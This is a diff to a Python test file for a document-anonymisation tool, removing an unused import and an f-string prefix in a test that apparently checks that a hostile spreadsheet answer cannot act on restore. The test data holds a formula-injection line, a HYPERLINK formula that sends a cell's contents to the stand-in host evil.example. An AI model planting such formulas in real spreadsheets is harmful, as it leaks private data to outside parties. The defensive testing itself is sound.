@@ -11,7 +11,7 @@ import pytest
 from benchmarks.corpus import ROSTER, letter, workbook
 from docanon.core import release as rel
 from docanon.core.access import Actor
-from docanon.core.errors import (Cancelled, Conflict, DocAnonError, ModelError, NotAuthorized, NotFound, ReleaseBlocked,
+from docanon.core.errors import (Cancelled, DocAnonError, ModelError, NotAuthorized, NotFound, ReleaseBlocked,
                                  VaultError)
 from docanon.core.release import verify_release
 from tests.core_helpers import StubModel, engine, release
@@ -243,7 +243,7 @@ def test_a_hostile_answer_cannot_act():
     e, cid, did = roster()
     tok = rows(release(e, cid, did, "csv")[0])[1][0]
     wb = openpyxl.Workbook()
-    wb.active.append([tok, f'=HYPERLINK("http://evil.example/?q="&A1,"open")', "=1+1"])
+    wb.active.append([tok, '=HYPERLINK("http://evil.example/?q="&A1,"open")', "=1+1"])
     b = io.BytesIO()
     wb.save(b)
     out, tg, rep = e.restore_file(cid, b.getvalue(), "ai.xlsx")
